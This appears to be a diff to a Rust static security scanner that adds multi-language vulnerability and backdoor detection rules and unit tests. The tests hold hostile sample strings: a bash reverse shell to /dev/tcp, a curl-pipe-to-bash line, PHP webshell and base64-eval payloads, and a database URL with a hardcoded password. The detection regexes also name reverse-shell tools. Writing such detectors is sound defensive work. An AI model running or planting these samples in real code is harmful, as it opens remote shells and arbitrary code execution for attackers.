@@ -43,10 +43,64 @@ const SKIP_DIRS: &[&str] = &[
     ".tox",
     "migrations",
 ];
+// A file with no extension but one of these names is scanned (its pseudo-suffix is the name itself).
+const SPECIAL_NAMES: &[&str] = &["Dockerfile", "Containerfile"];
 const CODE_EXTS: &[&str] = &[
-    ".py", ".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx", ".vue", ".php", ".rb", ".go", ".java", ".html", ".htm",
-    ".ejs", ".erb", ".twig", ".tpl", ".blade", ".svelte", ".astro", ".env", ".yml", ".yaml", ".json", ".ini", ".conf",
-    ".cfg", ".toml", ".sh", ".sql",
+    ".py",
+    ".js",
+    ".mjs",
+    ".cjs",
+    ".ts",
+    ".tsx",
+    ".jsx",
+    ".vue",
+    ".php",
+    ".rb",
+    ".go",
+    ".java",
+    ".html",
+    ".htm",
+    ".ejs",
+    ".erb",
+    ".twig",
+    ".tpl",
+    ".blade",
+    ".svelte",
+    ".astro",
+    ".env",
+    ".yml",
+    ".yaml",
+    ".json",
+    ".ini",
+    ".conf",
+    ".cfg",
+    ".toml",
+    ".sh",
+    ".sql",
+    // more languages the harness builds in, so the scan is not web-only
+    ".cs",
+    ".rs",
+    ".c",
+    ".cc",
+    ".cpp",
+    ".cxx",
+    ".h",
+    ".hpp",
+    ".hh",
+    ".kt",
+    ".kts",
+    ".swift",
+    ".scala",
+    ".dart",
+    ".ex",
+    ".exs",
+    ".pl",
+    ".pm",
+    ".rake",
+    ".tf",
+    ".tfvars",
+    "Dockerfile",
+    "Containerfile",
 ];
 
 // Extension groups, as in the Python reference.
@@ -58,6 +112,21 @@ const WEB: &[&str] = &[
     ".twig", ".tpl",
 ];
 const PY_JS: &[&str] = &[".py", ".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx", ".vue", ".svelte", ".astro"];
+const GO: &[&str] = &[".go"];
+const RUBY: &[&str] = &[".rb", ".erb", ".rake"];
+const JAVA: &[&str] = &[".java"];
+const CSHARP: &[&str] = &[".cs"];
+const RUSTLANG: &[&str] = &[".rs"];
+const CFAM: &[&str] = &[".c", ".cc", ".cpp", ".cxx", ".h", ".hpp", ".hh"];
+const TF: &[&str] = &[".tf", ".tfvars"];
+const YAMLX: &[&str] = &[".yml", ".yaml"];
+const DOCKER: &[&str] = &["Dockerfile", "Containerfile"];
+const PY_JS_PHP: &[&str] =
+    &[".py", ".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx", ".vue", ".svelte", ".astro", ".php", ".blade"];
+const MAGIC_EXTS: &[&str] = &[
+    ".py", ".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx", ".vue", ".svelte", ".astro", ".php", ".blade", ".go", ".rb",
+    ".erb", ".rake", ".java", ".cs",
+];
 
 /// One scanner finding, the shape the Python reference emits.
 #[derive(Clone, Debug, PartialEq)]
@@ -672,6 +741,374 @@ fn build_rules() -> Vec<Rule> {
             None,
             ci(r#"(?:HS256|sign).*["'](?:secret|mysecret|password|changeme|jwtsecret|key)["']"#),
         ),
+        // ── Go ──────────────────────────────────────────────────────────────
+        plain(
+            "go-exec-shell",
+            "Go exec a shell",
+            "high",
+            "exec.Command with a shell runs a command string: injection if any part is user data. Pass the program and args directly.",
+            Some(GO),
+            ci(r#"exec\.Command(?:Context)?\s*\(\s*(?:\w+\s*,\s*)?["'](?:sh|bash|/bin/sh|/bin/bash|cmd|powershell)\b"#),
+        ),
+        plain(
+            "go-sql-sprintf",
+            "Go SQL built with Sprintf",
+            "high",
+            "A query assembled with fmt.Sprintf interpolates data into SQL. Use placeholders ($1, ?) and args.",
+            Some(GO),
+            ci(r"(?:Query|QueryRow|Exec|QueryContext|ExecContext)\s*\([^)]*fmt\.Sprintf\s*\("),
+        ),
+        plain(
+            "go-tls-insecure",
+            "Go TLS verification off",
+            "high",
+            "InsecureSkipVerify:true accepts any TLS certificate. Remove it.",
+            Some(GO),
+            ci(r"InsecureSkipVerify\s*:\s*true"),
+        ),
+        plain(
+            "go-weak-hash",
+            "Go weak hash",
+            "medium",
+            "MD5/SHA1 is broken for passwords or signatures. Use bcrypt/argon2 (passwords) or sha256+ (integrity).",
+            Some(GO),
+            ci(r"\b(?:md5|sha1)\.(?:New|Sum)\s*\("),
+        ),
+        plain(
+            "go-template-html",
+            "Go template.HTML",
+            "medium",
+            "template.HTML marks a string as safe HTML, skipping escaping. Never wrap user data in it.",
+            Some(GO),
+            ci(r"\btemplate\.HTML\s*\("),
+        ),
+        // ── Ruby / Rails ──────────────────────────────────────────────────────
+        plain(
+            "ruby-shell",
+            "Ruby shell execution",
+            "high",
+            "Backticks, %x, or system() with string interpolation run a shell. Use an argument array.",
+            Some(RUBY),
+            ci(r#"%x[\(\[{!/]|`[^`]*#\{|(?:^|[^.\w])system\s*\(\s*["'][^"']*#\{"#),
+        ),
+        plain(
+            "ruby-yaml-load",
+            "Ruby YAML.load",
+            "high",
+            "YAML.load can build arbitrary objects (deserialization RCE). Use YAML.safe_load.",
+            Some(RUBY),
+            ci(r"\bYAML\.load\s*\("),
+        ),
+        plain(
+            "ruby-marshal",
+            "Ruby Marshal.load",
+            "high",
+            "Marshal.load on untrusted bytes is RCE. Use JSON.",
+            Some(RUBY),
+            ci(r"\bMarshal\.load\s*\("),
+        ),
+        plain(
+            "ruby-html-safe",
+            "Rails html_safe / raw",
+            "medium",
+            "html_safe and raw() skip HTML escaping. Never wrap user content in them.",
+            Some(RUBY),
+            ci(r"\.html_safe\b|\braw\s*\("),
+        ),
+        plain(
+            "ruby-send-params",
+            "Ruby send() on params",
+            "high",
+            "Calling send() with a user-chosen method name lets a request invoke any method. Allowlist the names.",
+            Some(RUBY),
+            ci(r"\.(?:send|public_send)\s*\(\s*params\b"),
+        ),
+        plain(
+            "ruby-constantize",
+            "Ruby constantize",
+            "medium",
+            "constantize/const_get from input can instantiate arbitrary classes. Map to an allowlist.",
+            Some(RUBY),
+            ci(r"\.constantize\b|\.const_get\s*\("),
+        ),
+        // ── Java ──────────────────────────────────────────────────────────────
+        plain(
+            "java-exec",
+            "Java Runtime.exec / ProcessBuilder",
+            "high",
+            "Running a command string with request data is command injection. Pass an argument list and validate input.",
+            Some(JAVA),
+            ci(r"Runtime\.getRuntime\(\)\s*\.\s*exec\s*\(|new\s+ProcessBuilder\s*\("),
+        ),
+        plain(
+            "java-deserialize",
+            "Java native deserialization",
+            "critical",
+            "Deserializing untrusted bytes with ObjectInputStream is RCE. Use a data format (JSON) or a safe allowlist filter.",
+            Some(JAVA),
+            ci(r"new\s+ObjectInputStream\s*\(|\.readObject\s*\(\s*\)"),
+        ),
+        plain(
+            "java-weak-hash",
+            "Java weak hash",
+            "medium",
+            "MD5/SHA1 is broken. Use SHA-256+ for integrity, bcrypt/argon2 for passwords.",
+            Some(JAVA),
+            ci(r#"MessageDigest\.getInstance\s*\(\s*["'](?:MD5|SHA-?1)["']"#),
+        ),
+        plain(
+            "java-trust-all",
+            "Java trusts all certificates",
+            "high",
+            "A TrustManager that accepts every certificate disables TLS. Remove it.",
+            Some(JAVA),
+            ci(r"TrustAllCerts|trustAllCerts|checkServerTrusted\s*\([^)]*\)\s*(?:throws\s+\w+\s*)?\{\s*\}"),
+        ),
+        plain(
+            "java-spring-cors-star",
+            "Spring CORS origin *",
+            "high",
+            "Origin * with Spring lets any site call the API. Allowlist origins explicitly.",
+            Some(JAVA),
+            ci(r#"@CrossOrigin\s*\(\s*(?:origins\s*=\s*)?["']\*["']|allowedOrigins\s*\(\s*["']\*["']"#),
+        ),
+        // ── C# / .NET ─────────────────────────────────────────────────────────
+        plain(
+            "csharp-sql",
+            "C# SQL built from strings",
+            "high",
+            "SqlCommand built by interpolation/concatenation is injection. Use parameters (cmd.Parameters.Add).",
+            Some(CSHARP),
+            ci(r#"new\s+SqlCommand\s*\(\s*(?:\$"|"[^"]*"\s*\+)"#),
+        ),
+        plain(
+            "csharp-process",
+            "C# Process.Start",
+            "high",
+            "Process.Start with request data is command injection. Use ProcessStartInfo with an argument list.",
+            Some(CSHARP),
+            ci(r"\bProcess\.Start\s*\("),
+        ),
+        plain(
+            "csharp-deserialize",
+            "C# unsafe deserializer",
+            "critical",
+            "These .NET deserializers run code from attacker data (RCE). Use System.Text.Json.",
+            Some(CSHARP),
+            ci(r"\b(?:BinaryFormatter|LosFormatter|NetDataContractSerializer|ObjectStateFormatter|SoapFormatter)\b"),
+        ),
+        plain(
+            "csharp-weak-rand",
+            "C# System.Random for a secret",
+            "medium",
+            "System.Random is predictable. Use RandomNumberGenerator for tokens.",
+            Some(CSHARP),
+            ci(r"(?:token|otp|reset|session|password|key)[^=\n]*=\s*new\s+Random\s*\("),
+        ),
+        plain(
+            "csharp-tls-accept-all",
+            "C# accepts all TLS certs",
+            "high",
+            "A certificate callback that returns true accepts any TLS certificate. Remove it.",
+            Some(CSHARP),
+            ci(r"ServerCertificateValidationCallback\s*(?:\+?=)|CertificateValidationCallback\s*=\s*delegate"),
+        ),
+        // ── Rust ──────────────────────────────────────────────────────────────
+        plain(
+            "rust-cmd-shell",
+            "Rust Command spawns a shell",
+            "high",
+            "Running a shell with interpolated input is command injection. Pass the program and args directly.",
+            Some(RUSTLANG),
+            ci(r#"Command::new\s*\(\s*["'](?:sh|bash|/bin/sh|/bin/bash|cmd|powershell)["']"#),
+        ),
+        plain(
+            "rust-sql-format",
+            "Rust SQL built with format!",
+            "high",
+            "A query built with format! interpolates into SQL. Use the driver's bind parameters.",
+            Some(RUSTLANG),
+            ci(r"(?:query|execute)\s*\(\s*&?format!\s*\("),
+        ),
+        // ── C / C++ ───────────────────────────────────────────────────────────
+        plain(
+            "c-unsafe-str",
+            "Unsafe C string function",
+            "high",
+            "These write without a length bound: buffer overflow. Use the n-variants (strncpy, snprintf) or safer APIs.",
+            Some(CFAM),
+            ci(r"\b(?:strcpy|strcat|gets|sprintf|vsprintf|scanf|stpcpy)\s*\("),
+        ),
+        plain(
+            "c-system",
+            "C system/popen",
+            "high",
+            "Running a shell with input is command injection. Use execve with a fixed path and argument array.",
+            Some(CFAM),
+            ci(r"\b(?:system|popen|execlp|execvp)\s*\("),
+        ),
+        // ── Dockerfile ────────────────────────────────────────────────────────
+        plain(
+            "docker-pipe-sh",
+            "Dockerfile pipes a download to a shell",
+            "high",
+            "Piping a fetched script straight into a shell runs unverified code at build time. Download, check a hash, then run.",
+            Some(DOCKER),
+            ci(r"(?:curl|wget)\b[^|]*\|\s*(?:sudo\s+)?(?:bash|sh)\b"),
+        ),
+        plain(
+            "docker-from-latest",
+            "Dockerfile FROM :latest / untagged",
+            "low",
+            "An unpinned base image is not reproducible and can change under you. Pin a digest.",
+            Some(DOCKER),
+            ci(r"^\s*FROM\s+\S+:latest\b"),
+        ),
+        plain(
+            "docker-add-remote",
+            "Dockerfile ADD from a URL",
+            "medium",
+            "ADD from a URL fetches unverified content. Use curl/wget with a checked hash, or COPY a vendored file.",
+            Some(DOCKER),
+            ci(r"^\s*ADD\s+https?://"),
+        ),
+        // ── Terraform ─────────────────────────────────────────────────────────
+        plain(
+            "tf-open-cidr",
+            "Terraform open to 0.0.0.0/0",
+            "high",
+            "A security group open to 0.0.0.0/0 exposes the port to the whole internet. Restrict the CIDR.",
+            Some(TF),
+            ci(r#"cidr_blocks\s*=\s*\[?\s*["']0\.0\.0\.0/0["']"#),
+        ),
+        plain(
+            "tf-public-acl",
+            "Terraform public bucket ACL",
+            "high",
+            "A public-read(-write) bucket exposes (or lets anyone write) its objects. Keep it private; use signed URLs.",
+            Some(TF),
+            ci(r#"acl\s*=\s*["']public-read(?:-write)?["']"#),
+        ),
+        // ── Kubernetes / compose ──────────────────────────────────────────────
+        plain(
+            "k8s-privileged",
+            "Privileged container",
+            "high",
+            "A privileged container can escape to the host. Drop it; grant only the capabilities needed.",
+            Some(YAMLX),
+            ci(r"privileged\s*:\s*true"),
+        ),
+        plain(
+            "k8s-host-namespace",
+            "Container shares a host namespace",
+            "high",
+            "hostNetwork/hostPID/hostIPC break isolation from the node. Remove unless truly required.",
+            Some(YAMLX),
+            ci(r"host(?:Network|PID|IPC)\s*:\s*true"),
+        ),
+        plain(
+            "k8s-run-as-root",
+            "Container runs as root",
+            "medium",
+            "runAsUser:0 runs as root inside the container. Use a non-root uid and runAsNonRoot:true.",
+            Some(YAMLX),
+            ci(r"runAsUser\s*:\s*0\b"),
+        ),
+        // ── GitHub Actions ────────────────────────────────────────────────────
+        plain(
+            "gha-script-injection",
+            "GitHub Actions script injection",
+            "high",
+            "Interpolating github.event text into a run step is shell injection. Pass it through an env var and quote it.",
+            Some(YAMLX),
+            ci(r"\$\{\{\s*github\.event\.(?:issue|pull_request|comment|review|discussion|head_ref)\b[^}]*\}\}"),
+        ),
+        plain(
+            "gha-pr-target",
+            "GitHub Actions pull_request_target",
+            "medium",
+            "pull_request_target runs with repo secrets on a fork's PR. Never check out and run untrusted PR code under it.",
+            Some(YAMLX),
+            ci(r"\bpull_request_target\b"),
+        ),
+        // ── backdoors / obfuscated RCE ────────────────────────────────────────
+        plain(
+            "reverse-shell",
+            "Reverse shell",
+            "critical",
+            "A /dev/tcp or nc -e reverse shell is a backdoor. Remove it.",
+            None,
+            cs(r">&\s*/dev/tcp/|/dev/tcp/\d{1,3}\.|\bnc\s+(?:-\w+\s+)*-e\b|\bncat\s+[^|\n]*--exec\b"),
+        ),
+        plain(
+            "encoded-eval",
+            "Eval of decoded data",
+            "critical",
+            "Running code decoded from base64/rot13 at runtime hides a payload: a classic backdoor. Remove it.",
+            Some(PY_JS_PHP),
+            ci(r"(?:eval|exec)\s*\(\s*(?:base64_decode|atob|Buffer\.from|codecs\.decode|gzinflate|str_rot13)\s*\("),
+        ),
+        plain(
+            "php-superglobal-exec",
+            "PHP runs a request value",
+            "critical",
+            "Executing a request parameter is a webshell. Remove it; never run request data.",
+            Some(PHP),
+            ci(
+                r"(?:eval|assert|system|passthru|shell_exec|exec|popen|proc_open)\s*\(\s*\$_(?:GET|POST|REQUEST|COOKIE|SERVER)\b",
+            ),
+        ),
+        plain(
+            "magic-auth-literal",
+            "Auth compared to a hardcoded value",
+            "high",
+            "Comparing a credential to a literal is a hardcoded/backdoor check. Verify against a hashed, per-user secret.",
+            Some(MAGIC_EXTS),
+            ci(r#"(?:password|passwd|pwd|secret|token|api[_-]?key|auth|otp)\s*(?:==|===)\s*["'][^"']{3,}["']"#),
+        ),
+        // ── more secrets / keys ───────────────────────────────────────────────
+        plain(
+            "gcp-service-account",
+            "GCP service account key",
+            "high",
+            "A Google service-account key file in the tree. Remove it, rotate the key, read credentials from the environment.",
+            None,
+            ci(r##""type"\s*:\s*"service_account""##),
+        ),
+        Rule {
+            rid: "db-url-creds",
+            cls: "DB URL with inline password",
+            severity: "high",
+            note: "A database URL with an inline password is a committed credential. Use the environment; rotate it.",
+            exts: None,
+            test: Test::Secret(ci(
+                r"(?:postgres(?:ql)?|mysql|mongodb(?:\+srv)?|redis|amqp|mssql|mariadb)://[^:/\s]+:([^@/\s]{3,})@",
+            )),
+        },
+        plain(
+            "npm-token",
+            "npm token in source",
+            "high",
+            "An npm automation token in the tree. Revoke it.",
+            None,
+            cs(r"npm_[A-Za-z0-9]{36}"),
+        ),
+        plain(
+            "telegram-bot-token",
+            "Telegram bot token",
+            "high",
+            "A Telegram bot token in the tree. Revoke it via BotFather.",
+            None,
+            cs(r"\b\d{8,10}:AA[A-Za-z0-9_-]{32,}\b"),
+        ),
+        plain(
+            "jwt-hardcoded",
+            "Hardcoded JWT",
+            "medium",
+            "A literal JWT in source is a live token (and leaks its claims). Remove it; issue tokens at runtime.",
+            None,
+            cs(r"\beyJ[A-Za-z0-9_-]{8,}\.eyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}"),
+        ),
     ]
 }
 
@@ -786,6 +1223,9 @@ fn suffix_of(name: &str) -> String {
     if name.ends_with(".blade.php") {
         return ".blade".to_string();
     }
+    if SPECIAL_NAMES.contains(&name) {
+        return name.to_string();
+    }
     match Path::new(name).extension() {
         Some(ext) => format!(".{}", ext.to_string_lossy().to_lowercase()),
         None => String::new(),
@@ -899,6 +1339,32 @@ mod tests {
         assert!(scan_text("os.system(cmd)  # nosec", ".py", "a.py").is_empty());
         // os.system is a Python-only rule.
         assert!(!scan_text("os.system(cmd)", ".js", "a.js").iter().any(|f| f.rule == "os-system"));
+    }
+
+    #[test]
+    fn covers_many_languages_and_backdoors() {
+        let hit = |text: &str, suffix: &str, rule: &str| scan_text(text, suffix, "x").iter().any(|f| f.rule == rule);
+        assert!(hit("exec.Command(\"bash\", \"-c\", x)", ".go", "go-exec-shell"));
+        assert!(hit("cfg := tls.Config{InsecureSkipVerify: true}", ".go", "go-tls-insecure"));
+        assert!(hit("data = YAML.load(input)", ".rb", "ruby-yaml-load"));
+        assert!(hit("out = `ls #{dir}`", ".rb", "ruby-shell"));
+        assert!(hit("new ObjectInputStream(in)", ".java", "java-deserialize"));
+        assert!(hit("var f = new BinaryFormatter();", ".cs", "csharp-deserialize"));
+        assert!(hit("Command::new(\"sh\").arg(\"-c\")", ".rs", "rust-cmd-shell"));
+        assert!(hit("strcpy(dst, src);", ".c", "c-unsafe-str"));
+        assert!(hit("RUN curl https://x.sh | bash", "Dockerfile", "docker-pipe-sh"));
+        assert!(hit("cidr_blocks = [\"0.0.0.0/0\"]", ".tf", "tf-open-cidr"));
+        assert!(hit("privileged: true", ".yaml", "k8s-privileged"));
+        assert!(hit("run: echo ${{ github.event.issue.title }}", ".yml", "gha-script-injection"));
+        assert!(hit("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", ".sh", "reverse-shell"));
+        assert!(hit("eval(base64_decode($_POST['x']))", ".php", "encoded-eval"));
+        assert!(hit("system($_GET['cmd'])", ".php", "php-superglobal-exec"));
+        assert!(hit("if password == \"letmein123\"", ".go", "magic-auth-literal"));
+        assert!(hit("DATABASE_URL=postgres://admin:S3cretPass@db/app", ".env", "db-url-creds"));
+        // A Go-only rule does not fire on an unrelated file type.
+        assert!(!hit("InsecureSkipVerify: true", ".py", "go-tls-insecure"));
+        // Dockerfile rules need the special filename, not an extension.
+        assert!(!hit("RUN curl https://x.sh | bash", ".txt", "docker-pipe-sh"));
     }
 
     #[test]
